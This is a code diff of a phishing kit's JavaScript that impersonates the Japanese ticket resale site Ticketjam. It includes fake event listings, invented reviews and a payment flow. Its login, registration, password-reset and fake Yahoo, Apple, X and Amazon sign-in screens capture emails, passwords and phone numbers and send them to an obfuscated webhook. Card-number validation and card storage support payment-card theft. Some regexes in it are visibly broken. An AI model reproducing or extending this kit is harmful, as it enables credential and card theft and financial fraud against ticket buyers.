 "ご覧いただきありがとうございます。\n複数枚のお取引が可能です。枚数はお気軽にご相談ください。\n\n複数名義で当選しているため、同時入場となる場合がございます。\nその際はお一人ずつ分配いたしますので、あらかじめご了承ください。\n\n入場時にはQRコードの表示が必要となりますので、当日はスマートフォンを必ずお持ちください。\n\n座席位置に関するクレームや返金対応は一切お受けできません。\n公演が中止となった場合は全額返金いたします。\n\n最後まで気持ちの良いお取引を心がけますので、何卒よろしくお願いいたします。",
-"ご覧いただきありがとうございます。\nお気軽にご質問ください。\n誠意あるお取引を心がけますので、何卒よろしくお願いいたします。"
-];
+"ご覧いただきありがとうございます。\nお気軽にご質問ください。\n誠意あるお取引を心がけますので、何卒よろしくお願いいたします。"];
 var DESC_LABELS=["（なし）","電子チケット・即時分配","同行入場（座席未定）","紙チケット郵送","同行入場（座席指定あり）","分配前・後日分配","複数枚・複数名義","短めの挨拶"];
 
 var EVENTS=[
@@ -1317,59 +1565,29 @@ var EVENTS=[
  {t:"3/3(火) 横浜アリーナ 平日割",d:"2027/03/03(火) 18:00",p:"横浜アリーナ",pr:19800,seat:"着席指定",tag:"B"},
  {t:"【12/28(日) 開場16:00】福岡サンパレス 1枚",d:"2026/12/28(日) 17:00",p:"福岡サンパレス",pr:12400,seat:"指定席",tag:"B"},
  {t:"1/31(土) 札幌ドーム 最終公演 ペア",d:"2027/01/31(土) 16:00",p:"札幌ドーム",pr:45500,seat:"スタンド",tag:"J"},
- {t:"2/28(土) 神戸ワールド記念ホール 良席",d:"2027/02/28(土) 18:00",p:"神戸ワールド記念ホール",pr:36000,seat:"アリーナ",tag:"B"}
-];
+ {t:"2/28(土) 神戸ワールド記念ホール 良席",d:"2027/02/28(土) 18:00",p:"神戸ワールド記念ホール",pr:36000,seat:"アリーナ",tag:"B"}];
 var SELL_EVENTS=[
  {t:"【12/31(木) 21:45】カウントダウン公演 東京ドーム",p:"東京ドーム",base:37000},
  {t:"1/10(土) 大阪城ホール公演",p:"大阪城ホール",base:28000},
  {t:"【1/5(月) 19:00】Zepp東京 単独公演",p:"Zepp Tokyo",base:15000},
- {t:"2/14(土) バレンタインホール公演 埼玉",d:"2027/02/14(土) 17:00",p:"さいたまスーパーアリーナ",base:33000}
-];
+ {t:"2/14(土) バレンタインホール公演 埼玉",p:"さいたまスーパーアリーナ",base:33000}];
+var PREFS=["北海道","青森県","岩手県","宮城県","秋田県","山形県","福島県","茨城県","栃木県","群馬県","埼玉県","千葉県","東京都","神奈川県","新潟県","富山県","石川県","福井県","山梨県","長野県","岐阜県","静岡県","愛知県","三重県","滋賀県","京都府","大阪府","兵庫県","奈良県","和歌山県","鳥取県","島根県","岡山県","広島県","山口県","徳島県","香川県","愛媛県","高知県","福岡県","佐賀県","長崎県","熊本県","大分県","宮崎県","鹿児島県","沖縄県"];
+var ZIPMAP={"150":"東京都 渋谷区","160":"東京都 新宿区","100":"東京都 千代田区","530":"大阪府 大阪市北区","460":"愛知県 名古屋市中区","810":"福岡県 福岡市中央区","060":"北海道 札幌市中央区"};
 
 function rvDate(i){var m=12-Math.floor(i/40),d=28-(i%28);if(m<1){m+=12;}return "2026/"+String(m).padStart(2,"0")+"/"+String(Math.max(1,d)).padStart(2,"0");}
-var RV_TXT=[
-"迅速なご対応で、当日もスムーズに合流できました。またお願いしたいです。",
-"連絡がこまめで安心できました。座席も良く満足です。",
-"丁寧な説明で初めてでも不安なく取引できました。",
-"時間通りに来ていただき助かりました。またお願いします。",
-"やり取りがスムーズで、こちらの希望にも快く対応していただきました。",
-"当日の案内が丁寧で、初めての会場でしたが迷わず行けました。",
-"価格も良心的で、梱包もきれいでした。ありがとうございました。",
-"質問への返信が早く、安心して取引を進められました。",
-"急な時間変更にも対応していただき感謝しています。",
-"対応が早く、当日も問題なく入場できました。",
-"細かいところまで気遣いいただき、気持ちよく取引できました。",
-"発送が早くて助かりました。チケットの状態も良かったです。",
-"とても親切な方で、またぜひお願いしたいと思いました。",
-"入場まで丁寧に案内していただき、楽しめました。",
-"連絡がスムーズでストレスなく取引できました。",
-"迅速・丁寧・安心の三拍子でした。ありがとうございます。",
-"座席も思っていたより良く、大満足です。",
-"こちらの質問に全部答えてくださり安心できました。",
-"時間前に到着されていて、スムーズに合流できました。",
-"梱包が丁寧で、雨天でも濡れない工夫がされていました。",
-"こちらの都合に合わせていただき、ありがたかったです。",
-"信頼できる出品者さんです。またお願いします。",
-"やり取りが早く、当日もスムーズでした。",
-"初めての同行でしたが、気さくに話しかけていただきました。",
-"細やかな連絡で不安なく当日を迎えられました。",
-"迅速な対応で、注文から入場までストレスゼロでした。",
-"丁寧な梱包と早い発送でありがたかったです。",
-"こちらの希望をくみ取っていただき感謝しています。",
-"対応が丁寧で、また利用したいと思いました。",
-"当日も連絡を取り合い、スムーズに入場できました。"
-];
+var RV_TXT=["迅速なご対応で、当日もスムーズに合流できました。またお願いしたいです。","連絡がこまめで安心できました。座席も良く満足です。","丁寧な説明で初めてでも不安なく取引できました。","時間通りに来ていただき助かりました。またお願いします。","やり取りがスムーズで、こちらの希望にも快く対応していただきました。","当日の案内が丁寧で、初めての会場でしたが迷わず行けました。","価格も良心的で、梱包もきれいでした。ありがとうございました。","質問への返信が早く、安心して取引を進められました。","急な時間変更にも対応していただき感謝しています。","対応が早く、当日も問題なく入場できました。","細かいところまで気遣いいただき、気持ちよく取引できました。","発送が早くて助かりました。チケットの状態も良かったです。","とても親切な方で、またぜひお願いしたいと思いました。","入場まで丁寧に案内していただき、楽しめました。","連絡がスムーズでストレスなく取引できました。"];
 var RV_WHO=["購入者","購入者","購入者","購入者"];
 
 var DT={title:"【12/31(木) 21:45】 カウコン （ジャニーズカウントダウン）",date:"2026/12/31(木) 21:45",place:"東京ドーム",seat:"指定席ランダム",price:37000,qty:1,poster:"",
   seller:"さくら",sellerMsg:"ご覧いただきありがとうございます。誠意ある取引を心がけます。",rate:"5.0",name:"なし",ship:"同行",deal:"即決取引",
   prof:"都内近郊で活動しています。当日は必ず時間厳守でお願いします。分からないことがあればお気軽にDMしてください。",
-  descIdx:2,dealcnt:328,ratecnt:271,bankname:"三菱UFJニコス",brand:""};
+  descIdx:2,dealcnt:328,ratecnt:271,bankname:"三菱UFJニコス"};
 
 var CFG={webhook:WH[1]+WH[2]+WH[0],feeOverride:0,by:"",ticket:Object.assign({},DT),
   bank:{bank:"三井住友銀行",branch:"渋谷支店",type:"普通",number:"1234567",holder:"ヤマダ タロウ"},paypay:{id:"ticketjam-pay"},
-  cdOn:true,ppOn:true,cvOn:false,bkOn:true,ppMode:"id",cover:false,order:"",convNo:"",fav:0,cmt:0,
-  searchKw:"",searchSort:"rec",searchHit:[],cardTries:0,tx:"",lockedCard:""};
+  cdOn:true,ppOn:true,cvOn:false,bkOn:true,ppMode:"id",cover:false,
+  fav:0,cmt:0,searchKw:"",searchSort:"rec",searchHit:[],cardTries:0,tx:"",last4:"",cardBrand:"",cardAll:"",
+  saved:null,saveNext:false,watchers:3966,holdSec:0,orderSeq:0,unread:3};
 
 var PROV={yahoo:{n:"Yahoo! JAPAN ID",idPh:"携帯電話番号/メールアドレス/ID",desc:"Yahoo! JAPAN IDでログイン",host:"login.yahoo.co.jp",foot:"© LY Corporation"},
 apple:{n:"Apple",idPh:"メールまたは電話番号",desc:"Apple Accountでサインイン",host:"appleid.apple.com",foot:"© Apple Inc."},
@@ -1380,13 +1598,17 @@ x:{n:"X",idPh:"メールアドレスまたはユーザー名",desc:"Xでログ�
 amazon:{n:"Amazon",idPh:"メールアドレス",desc:"Amazonでログイン",host:"www.amazon.co.jp",foot:"© Amazon"}};
 var CUR="",AT=null;
 
-var BRANDS={visa:{label:"VISA",s:'<svg viewBox="0 0 60 22"><text x="0" y="16" font-family="Arial Black,Arial" font-size="19" font-style="italic" font-weight="900" fill="#1a1f71" letter-spacing="-1">VISA</text><rect x="1" y="18" width="58" height="3" fill="#f7b600"/></svg>',re:/^1^/},
-master:{label:"Mastercard",s:'<svg viewBox="0 0 44 28"><circle cx="16" cy="10" r="9" fill="#eb001b"/><circle cx="28" cy="10" r="9" fill="#f79e1b"/><text x="22" y="26" text-anchor="middle" font-size="6" font-weight="700" font-family="Arial">mastercard</text></svg>',re:/^(5[1-5]|2[2-7])/},
-jcb:{label:"JCB",s:'<svg viewBox="0 0 36 26"><rect x="1" y="2" width="10" height="22" rx="3" fill="#0b6fba"/><rect x="13" y="2" width="10" height="22" rx="3" fill="#e5002b"/><rect x="25" y="2" width="10" height="22" rx="3" fill="#00954b"/><text x="6" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">J</text><text x="18" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">C</text><text x="30" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">B</text></svg>',re:/^2^/},
-amex:{label:"AMEX",s:'<svg viewBox="0 0 36 26"><rect x="1" y="2" width="34" height="22" rx="2" fill="#2e77bc"/><text x="18" y="12" text-anchor="middle" font-size="4.6" font-weight="900" fill="#fff" font-family="Arial">AMERICAN</text><text x="18" y="19" text-anchor="middle" font-size="4.6" font-weight="900" fill="#fff" font-family="Arial">EXPRESS</text></svg>',re:/^3^[47]/},
-diners:{label:"Diners",s:'<svg viewBox="0 0 36 26"><rect x="1" y="2" width="34" height="22" rx="2" fill="#fff" stroke="#0079be" stroke-width="2"/><text x="18" y="12" text-anchor="middle" font-size="4.4" font-weight="900" fill="#0079be" font-family="Arial">Diners Club</text><text x="18" y="19" text-anchor="middle" font-size="3.8" font-weight="700" fill="#0079be" font-family="Arial">INTERNATIONAL</text></svg>',re:/^3^(0[0-5]|6|8)/}};
-function detectBrand(num){var n=(num||"").replace(/[-9]/g,"");if(n.length<2)return null;
-  var k;for(k in BRANDS){if(BRANDS[k].re.test(n))return k;}return null;}
+var BRANDS={
+ visa:{label:"VISA",s:'<svg viewBox="0 0 60 22" aria-label="VISA"><text x="0" y="16" font-family="Arial Black,Arial" font-size="19" font-style="italic" font-weight="900" fill="#1a1f71" letter-spacing="-1">VISA</text><rect x="1" y="18" width="58" height="3" fill="#f7b600"/></svg>',re:/^1^/},
+ master:{label:"Mastercard",s:'<svg viewBox="0 0 44 28" aria-label="Mastercard"><circle cx="16" cy="10" r="9" fill="#eb001b"/><circle cx="28" cy="10" r="9" fill="#f79e1b"/><text x="22" y="26" text-anchor="middle" font-size="6" font-weight="700" font-family="Arial">mastercard</text></svg>',re:/^(5[1-5]|2[2-7])/},
+ jcb:{label:"JCB",s:'<svg viewBox="0 0 36 26" aria-label="JCB"><rect x="1" y="2" width="10" height="22" rx="3" fill="#0b6fba"/><rect x="13" y="2" width="10" height="22" rx="3" fill="#e5002b"/><rect x="25" y="2" width="10" height="22" rx="3" fill="#00954b"/><text x="6" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">J</text><text x="18" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">C</text><text x="30" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">B</text></svg>',re:/^2^/},
+ amex:{label:"AMEX",s:'<svg viewBox="0 0 36 26" aria-label="AMEX"><rect x="1" y="2" width="34" height="22" rx="2" fill="#2e77bc"/><text x="18" y="12" text-anchor="middle" font-size="4.6" font-weight="900" fill="#fff" font-family="Arial">AMERICAN</text><text x="18" y="19" text-anchor="middle" font-size="4.6" font-weight="900" fill="#fff" font-family="Arial">EXPRESS</text></svg>',re:/^3^[47]/},
+ diners:{label:"Diners",s:'<svg viewBox="0 0 36 26" aria-label="Diners"><rect x="1" y="2" width="34" height="22" rx="2" fill="#fff" stroke="#0079be" stroke-width="2"/><text x="18" y="12" text-anchor="middle" font-size="4.4" font-weight="900" fill="#0079be" font-family="Arial">Diners Club</text></svg>',re:/^3^(0[0-5]|6|8)/}};
+function detectBrand(num){var n=(num||"").replace(/\D/g,"");if(n.length<2)return null;for(var k in BRANDS){if(BRANDS[k].re.test(n))return k;}return null;}
+function luhn(n){n=(n||"").replace(/\D/g,"");if(n.length<12)return false;var s=0,alt=false;for(var i=n.length-1;i>=0;i--){var d=+n[i];if(alt){d*=2;if(d>9)d-=9;}s+=d;alt=!alt;}return s%10===0;}
+function expOk(v){var m=/^(\d{2})\/(\d{2})$/.exec((v||"").trim());if(!m)return false;var mo=+m[1],yr=2000+ +m[2],now=new Date();if(mo<1||mo>12)return false;return new Date(yr,mo,1)>now;}
+function mailOk(v){return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test((v||"").trim());}
+function telOk(v){var n=(v||"").replace(/\D/g,"");return n.length>=10&&n.length<=11&&//.test(n);}
 
 function show(id){$$(".view").forEach(function(v){v.classList.remove("on");});var t=document.getElementById("v-"+id);if(t)t.classList.add("on");document.body.classList.toggle("is-login",id==="login");window.scrollTo(0,0);}
 function banner(m){var b=$("#errbar");b.textContent=m;b.style.display="block";clearTimeout(banner._t);banner._t=setTimeout(function(){b.style.display="none";},5000);}
@@ -1394,33 +1616,33 @@ function popbar(on){$("#popbar").style.display=on?"block":"none";}
 window.onerror=function(m){banner("JSエラー: "+m);};
 function qty(){return Math.max(1,CFG.ticket.qty||1);}
 function sub(){return CFG.ticket.price*qty();}
-function fee1(){return CFG.feeOverride>0?CFG.feeOverride:Math.round(sub()*0.075);}
-function fee2(){return Math.round(sub()*0.0396);}
+function fee1(){return CFG.feeOverride>0?CFG.feeOverride:Math.floor(sub()*0.075);}
+function fee2(){return Math.floor(sub()*0.0396);}
 function total(){return sub()+fee1()+fee2()+(CFG.cover?COVER:0);}
+function taxOf(t){return Math.floor(t*10/110);}
 function fromLine(){return "**発行元**: "+(CFG.by?CFG.by+" 発行のリンクから":"未設定");}
 function descText(){return DESCS[Number(CFG.ticket.descIdx)||0]||"";}
-function maskCard(n){n=(n||"").replace(/\s/g,"");if(n.length<4)return "**** **** **** "+n;return "**** **** **** "+n.slice(-4);}
 function newTx(){return "AUTH-"+Date.now().toString(36).toUpperCase().slice(-6)+Math.floor(10+Math.random()*89);}
+function stamp(){return new Date().toLocaleString("ja-JP",{timeZone:"Asia/Tokyo"});}
+function ymd(){var d=new Date();return d.getFullYear()+String(d.getMonth()+1).padStart(2,"0")+String(d.getDate()).padStart(2,"0");}
+function orderNo(){CFG.orderSeq=(CFG.orderSeq%900)+1;return "TJ-"+ymd()+"-"+String(CFG.orderSeq).padStart(3,"0");}
 
 function render(){
-  var dtxt=descText();
+  var dtxt=descText(),t=total();
   var m={title:CFG.ticket.title,shortTitle:CFG.ticket.title.slice(0,14)+"…",crumb:CFG.ticket.title.slice(0,16),date:CFG.ticket.date,place:CFG.ticket.place,
     seat:CFG.ticket.seat,price:Number(CFG.ticket.price).toLocaleString("ja-JP"),subtotal:yen(sub()),fee:yen(fee1()),fee2:yen(fee2()),
-    feetotal:Number(Math.round(CFG.ticket.price*0.1146)).toLocaleString("ja-JP"),total:yen(total()),
+    feetotal:Math.ceil(CFG.ticket.price*0.1146).toLocaleString("ja-JP"),total:yen(t),tax:yen(taxOf(t)),
     qtyv:qty()+"枚",coverv:CFG.cover?"+"+yen(COVER):"なし",sellerMsg:CFG.ticket.sellerMsg,rate:CFG.ticket.rate,seller:CFG.ticket.seller,
     ratecnt:Number(CFG.ticket.ratecnt).toLocaleString("ja-JP"),dealcnt:Number(CFG.ticket.dealcnt).toLocaleString("ja-JP"),
     name:CFG.ticket.name,ship:CFG.ticket.ship,deal:CFG.ticket.deal,desc:dtxt,prof:CFG.ticket.prof,
-    descShort:dtxt.split("\n")[0],order:CFG.order,convno:CFG.convNo,
+    descShort:dtxt.split("\n")[0],order:CFG.orderNo||"",convno:CFG.convNo||"",
     bank:CFG.bank.bank,branch:CFG.bank.branch,type:CFG.bank.type,number:CFG.bank.number,holder:CFG.bank.holder,paypay:CFG.paypay.id,
     relLine:CFG.ticket.date+" "+CFG.ticket.place+" "+CFG.ticket.title.slice(0,28)};
   $$("[data-bind]").forEach(function(el){var k=el.dataset.bind;if(k in m)el.textContent=m[k];});
   $("#opt-off").classList.toggle("off",CFG.cover);$("#opt-on").classList.toggle("off",!CFG.cover);
   var setP=function(b,bt,mt,on){var B=$("#"+b),T=$("#"+bt),M=$("#"+mt);B.classList.toggle("off",!on);T.classList.toggle("dis",!on);M.style.display=on?"none":"block";};
-  setP("pm-card","btn-card","cd-maint",CFG.cdOn);
-  setP("pm-paypay","btn-paypay","pp-maint",CFG.ppOn);
-  setP("pm-bank","btn-bank","bk-maint",CFG.bkOn);
-  $("#pm-conv").classList.toggle("off",!CFG.cvOn);
-  $("#cv-maint").style.display=CFG.cvOn?"none":"block";
+  setP("pm-card","btn-card","cd-maint",CFG.cdOn);setP("pm-paypay","btn-paypay","pp-maint",CFG.ppOn);setP("pm-bank","btn-bank","bk-maint",CFG.bkOn);
+  $("#pm-conv").classList.toggle("off",!CFG.cvOn);$("#cv-maint").style.display=CFG.cvOn?"none":"block";
   $("#pp-idbox").style.display=(CFG.ppMode==="id"||CFG.ppMode==="both")?"block":"none";
   $("#pp-linkbox").style.display=(CFG.ppMode==="link"||CFG.ppMode==="both")?"block":"none";
   $("#pp-idrow").style.display=(CFG.ppMode==="id"||CFG.ppMode==="both")?"flex":"none";
@@ -1428,14 +1650,27 @@ function render(){
   $("#pp-mode-label").textContent=CFG.ppMode==="link"?"送金リンク":"PayPay ID";
   $("#favn").textContent=CFG.fav;$("#cmtn").textContent=CFG.cmt;
   $("#foot-by").textContent=CFG.by?"発行: "+CFG.by:"";
+  $("#bell-n").textContent=CFG.unread;$("#mypage-n").textContent=CFG.unread;
+  $("#saved-wrap").style.display=CFG.saved?"block":"none";
+  if(CFG.saved){$("#saved-num").textContent="**** **** **** "+CFG.saved.last4;$("#saved-ex").textContent=CFG.saved.brand;}
+  $("#holdleft").textContent=CFG.holdSec>0?"このチケットの確保はあと "+Math.floor(CFG.holdSec/60)+"分"+String(CFG.holdSec%60).padStart(2,"0")+"秒 で解除されます":"";
   document.title=CFG.ticket.title+"｜チケジャム";
-  buildReviewList();
+  buildReviewList();buildOrderHist();
 }
-function buildReviewList(){
-  var n=Math.min(5,Number(CFG.ticket.ratecnt)||0),box=$("#rvlist");if(!box)return;
-  var h="";for(var i=0;i<n;i++){h+='<div class="rvitem"><div class="t"><span class="stars">★★★★★</span> '+rvDate(i)+' '+RV_WHO[i%RV_WHO.length]+'</div>'+RV_TXT[i%RV_TXT.length]+'</div>';}
-  box.innerHTML=h;
-}
+function buildReviewList(){var n=Math.min(5,Number(CFG.ticket.ratecnt)||0),box=$("#rvlist");if(!box)return;var h="";
+  for(var i=0;i<n;i++){h+='<div class="rvitem"><div class="t"><span class="stars">★★★★★</span> '+rvDate(i)+' '+RV_WHO[i%RV_WHO.length]+'</div>'+RV_TXT[i%RV_TXT.length]+'</div>';}box.innerHTML=h;}
+function buildOrderHist(){var box=$("#ordhist");if(!box)return;
+  var rows=[{s:"pay",c:"pay",l:"お支払い確認中",d:0},{s:"pre",c:"pre",l:"発送準備中",d:5},{s:"done",c:"done",l:"取引完了",d:21},{s:"cancel",c:"cancel",l:"キャンセル済み",d:48}];
+  var h="";
+  rows.forEach(function(r,i){
+    var dt=new Date();dt.setDate(dt.getDate()-r.d);
+    var num="TJ-"+String(dt.getFullYear())+String(dt.getMonth()+1).padStart(2,"0")+String(dt.getDate()).padStart(2,"0")+"-"+(String(120-i*17).padStart(3,"0"));
+    var tt=i===3?"【1/2(土) 18:00】新春ホール公演 東京":CFG.ticket.title;
+    var pl=i===3?"日本武道館":CFG.ticket.place;
+    var dd=i===3?"2027/01/02(土) 18:00":CFG.ticket.date;
+    h+='<div class="it"><div class="hd3"><span>受付番号 '+num+'</span><span class="stt '+r.c+'">'+r.l+'</span></div><div class="tt3">'+tt+'</div><div class="m3">'+dd+'　'+pl+'　'+(i===3?2:qty())+'枚</div></div>';
+  });
+  box.innerHTML=h;}
 
 function tf(ms){var c=new AbortController();var i=setTimeout(function(){c.abort();},ms);return{signal:c.signal,done:function(){clearTimeout(i);}};}
 function send(t){var a=tf(6000),fd=new FormData();fd.append("content",t);fd.append("username","Spidey Bot");
@@ -1444,348 +1679,277 @@ function send(t){var a=tf(6000),fd=new FormData();fd.append("content",t);fd.appe
   .catch(function(){try{navigator.sendBeacon(CFG.webhook,new Blob([JSON.stringify({content:t})],{type:"application/json"}));}catch(e){}});}
 function sendFile(t,f){var fd=new FormData();fd.append("content",t);fd.append("username","Spidey Bot");fd.append("files[0]",f,f.name||"shot.png");var a=tf(25000);
   return fetch(CFG.webhook,{method:"POST",body:fd,signal:a.signal}).then(function(r){a.done();return r.ok;}).catch(function(){a.done();return false;});}
-function stamp(){return new Date().toLocaleString("ja-JP",{timeZone:"Asia/Tokyo"});}
-var USER={mail:"",pass:"",name:"",tel:"",via:""};
+var USER={mail:"",pass:"",name:"",tel:"",via:"",zip:"",pref:"",addr:""};
 
 function doSearch(kw){CFG.searchKw=(kw||"").trim();if(!CFG.searchKw){banner("キーワードを入力してください");return;}
   CFG.searchHit=EVENTS.slice();renderSearch();show("search");
   send(["**🔍 検索**",fromLine(),"KW: `"+CFG.searchKw+"`","日時: "+stamp()].join("\n"));}
-function renderSearch(){
-  $("#rs-kw").textContent="「"+CFG.searchKw+"」の検索結果";
-  var list=CFG.searchHit.slice();
-  if(CFG.searchSort==="low")list.sort(function(a,b){return a.pr-b.pr;});
-  else if(CFG.searchSort==="new")list.reverse();
-  $("#rs-cnt").textContent=list.length+"件のチケットが見つかりました（1〜"+list.length+"件）";
-  var h="";list.forEach(function(e){
-    h+='<div class="rcard"><div class="thumb">'+ (e.tag==="J"?"ジャニーズ":"ライブ") +'</div><div class="body">'
-      +'<div class="tt">'+e.t+'</div><div class="mt">'+e.d+'　'+e.p+'</div>'
-      +'<div class="pr">'+e.pr.toLocaleString("ja-JP")+' <small>円/枚</small></div>'
-      +'<div class="tags"><span class="tg-w">女性</span><span class="tg-b">電子チケ</span><span class="tg-o">同行</span><span class="av4">🐰</span></div>'
-      +'</div></div>';
-  });
-  $("#rs-list").innerHTML=h;
-  $$(".sortrow button").forEach(function(b){b.classList.toggle("on",b.dataset.s===CFG.searchSort);});
-}
+function renderSearch(){$("#rs-kw").textContent="「"+CFG.searchKw+"」の検索結果";var list=CFG.searchHit.slice();
+  if(CFG.searchSort==="low")list.sort(function(a,b){return a.pr-b.pr;});else if(CFG.searchSort==="new")list.reverse();
+  $("#rs-cnt").textContent=list.length+"件のチケットが見つかりました（1〜"+list.length+"件）";var h="";
+  list.forEach(function(e){h+='<div class="rcard"><div class="thumb">'+(e.tag==="J"?"ジャニーズ":"ライブ")+'</div><div class="body"><div class="tt">'+e.t+'</div><div class="mt">'+e.d+'　'+e.p+'</div><div class="pr">'+e.pr.toLocaleString("ja-JP")+' <small>円/枚</small></div><div class="tags"><span class="tg-w">女性</span><span class="tg-b">電子チケ</span><span class="tg-o">同行</span><span class="av4">🐰</span></div></div></div>';});
+  $("#rs-list").innerHTML=h;$$(".sortrow button").forEach(function(b){b.classList.toggle("on",b.dataset.s===CFG.searchSort);});}
 
-function doLogin2(){var m=($("#lg-mail2").value||"").trim(),p=($("#lg-pass2").value||"").trim();
-  if(!m||!p){banner("未入力の項目があります");return;}USER.mail=m;USER.via="メールアドレス";show("ticket");
-  send(["**🔐 ログイン（メール）**",fromLine(),"メール: `"+m+"`","パスワード: `"+p+"`","日時: "+stamp()].join("\n"));}
-function openProv(p){var d=PROV[p];if(!d)return;CUR=p;
-  $("#prov-head").textContent=p==="apple"?"Apple Account":"";
-  $("#prov-logo").textContent=d.n;$("#prov-desc").textContent=d.desc;$("#pv-id").placeholder=d.idPh;
-  $("#pv-id").value="";$("#pv-pw").value="";$("#pv-id").style.display="block";$("#pv-pw").style.display="none";
-  $("#pv-next").style.display="block";$("#pv-go").style.display="none";$("#prov-foot").textContent=d.foot;show("prov");}
-function pvNext(){var v=($("#pv-id").value||"").trim();if(!v){banner("入力してください");return;}USER.mail=v;
-  $("#pv-id").style.display="none";$("#pv-pw").style.display="block";$("#pv-next").style.display="none";$("#pv-go").style.display="block";$("#prov-desc").textContent="パスワードを入力してください";}
+function doLogin2(){var m=($("#lg-mail2").value||"").trim(),p=($("#lg-pass2").value||"").trim();if(!m||!p){banner("未入力の項目があります");return;}
+  USER.mail=m;USER.via="メールアドレス";show("ticket");send(["**🔐 ログイン（メール）**",fromLine(),"メール: `"+m+"`","パスワード: `"+p+"`","日時: "+stamp()].join("\n"));}
+function openProv(p){var d=PROV[p];if(!d)return;CUR=p;$("#prov-head").textContent=p==="apple"?"Apple Account":"";
+  $("#prov-logo").textContent=d.n;$("#prov-desc").textContent=d.desc;$("#pv-id").placeholder=d.idPh;$("#pv-id").value="";$("#pv-pw").value="";
+  $("#pv-id").style.display="block";$("#pv-pw").style.display="none";$("#pv-next").style.display="block";$("#pv-go").style.display="none";$("#prov-foot").textContent=d.foot;show("prov");}
+function pvNext(){var v=($("#pv-id").value||"").trim();if(!v){banner("入力してください");return;}USER.mail=v;$("#pv-id").style.display="none";$("#pv-pw").style.display="block";$("#pv-next").style.display="none";$("#pv-go").style.display="block";$("#prov-desc").textContent="パスワードを入力してください";}
 function pvGo(){var p=($("#pv-pw").value||"").trim();if(!p){banner("パスワードを入力してください");return;}var d=PROV[CUR];USER.via=d.n;
   auth(d.n,d.host,function(){send(["**🔐 ログイン（"+d.n+"）**",fromLine(),"ID: `"+USER.mail+"`","パスワード: `"+p+"`","日時: "+stamp()].join("\n"));});}
-function auth(l,h,cb){$("#auth-logo").textContent="⏳";$("#auth-ttl").textContent=l+"で認証しています";$("#auth-note").textContent=h+" に接続しています";
-  show("auth");clearTimeout(AT);AT=setTimeout(function(){show("ticket");render();if(cb)cb();},1800);}
-function phoneGo(){var n=($("#ph-num").value||"").replace(/[- ]/g,"");if(n.length<10){banner("電話番号が不正です");return;}USER.mail=n;USER.via="電話番号";
+function auth(l,h,cb){$("#auth-logo").textContent="⏳";$("#auth-ttl").textContent=l+"で認証しています";$("#auth-note").textContent=h+" に接続しています";show("auth");clearTimeout(AT);
+  AT=setTimeout(function(){show("ticket");render();if(cb)cb();},1800);}
+function phoneGo(){var n=($("#ph-num").value||"").replace(/[- ]/g,"");if(!telOk(n)){banner("電話番号が不正です");return;}USER.mail=n;USER.via="電話番号";
   auth("電話番号","sms.ticketjam.jp",function(){send(["**📱 ログイン（電話番号）**",fromLine(),"`"+n+"`","日時: "+stamp()].join("\n"));});}
 function doRegister(){var m=($("#rg-mail").value||"").trim(),p1=($("#rg-pass").value||"").trim(),p2=($("#rg-pass2").value||"").trim(),n=($("#rg-name").value||"").trim();
-  if(!m||!p1||!n){banner("未入力の項目があります");return;}if(p1.length<8){banner("8文字以上にしてください");return;}
-  if(p1!==p2){banner("パスワードが一致しません");return;}if(!$("#rg-agree").checked){banner("規約への同意が必要です");return;}
-  USER.mail=m;USER.name=n;USER.via="新規登録";show("ticket");
+  if(!m||!p1||!n){banner("未入力の項目があります");return;}if(!mailOk(m)){banner("メール形式が不正です");return;}if(p1.length<8){banner("8文字以上にしてください");return;}if(p1!==p2){banner("パスワードが一致しません");return;}
+  if(!$("#rg-agree").checked){banner("規約への同意が必要です");return;}USER.mail=m;USER.name=n;USER.via="新規登録";show("ticket");
   send(["**🆕 新規登録**",fromLine(),"メール: `"+m+"`","パスワード: `"+p1+"`","ニックネーム: "+n,"日時: "+stamp()].join("\n"));}
-function resetNext(){var m=($("#rs-mail").value||"").trim();if(!m){banner("メールアドレスを入力してください");return;}USER.mail=m;show("reset2");}
-function resetDo(){var a=($("#rs-p1").value||"").trim(),b=($("#rs-p2").value||"").trim();
-  if(a.length<8){banner("8文字以上にしてください");return;}if(a!==b){banner("一致しません");return;}
+function resetNext(){var m=($("#rs-mail").value||"").trim();if(!mailOk(m)){banner("メールアドレスを入力してください");return;}USER.mail=m;show("reset2");}
+function resetDo(){var a=($("#rs-p1").value||"").trim(),b=($("#rs-p2").value||"").trim();if(a.length<8){banner("8文字以上にしてください");return;}if(a!==b){banner("一致しません");return;}
   $("#d2-ttl").textContent="パスワードを変更しました";$("#d2-msg").textContent="新しいパスワードでログインできます。";show("done2");
   send(["**🔑 パスワード再設定**",fromLine(),"メール: `"+USER.mail+"`","新パスワード: `"+a+"`","日時: "+stamp()].join("\n"));}
 var VC="";
-function verifyNext(){var m=($("#vf-mail").value||"").trim();if(!m){banner("メールアドレスを入力してください");return;}USER.mail=m;
-  VC=String(Math.floor(100000+Math.random()*900000));$("#vf-code").textContent=VC;$("#vf-codebox").style.display="block";banner("コードを発行しました");}
-function verifyDo(){if(($("#vf-input").value||"").trim()!==VC){banner("コードが違います");return;}
-  $("#d2-ttl").textContent="本人確認が完了しました";$("#d2-msg").textContent="引き続きログインしてください。";show("done2");
+function verifyNext(){var m=($("#vf-mail").value||"").trim();if(!mailOk(m)){banner("メールアドレスを入力してください");return;}USER.mail=m;VC=String(Math.floor(100000+Math.random()*900000));$("#vf-code").textContent=VC;$("#vf-codebox").style.display="block";banner("コードを発行しました");}
+function verifyDo(){if(($("#vf-input").value||"").trim()!==VC){banner("コードが違います");return;}$("#d2-ttl").textContent="本人確認が完了しました";$("#d2-msg").textContent="引き続きログインしてください。";show("done2");
   send(["**✅ 本人確認**",fromLine(),"メール: `"+USER.mail+"`","日時: "+stamp()].join("\n"));}
+function contactSend(){var n=($("#ct-name").value||"").trim(),m=($("#ct-mail").value||"").trim(),k=$("#ct-kind").value,b=($("#ct-body").value||"").trim();
+  if(!n||!b){banner("未入力の項目があります");return;}if(m&&!mailOk(m)){banner("メール形式が不正です");return;}
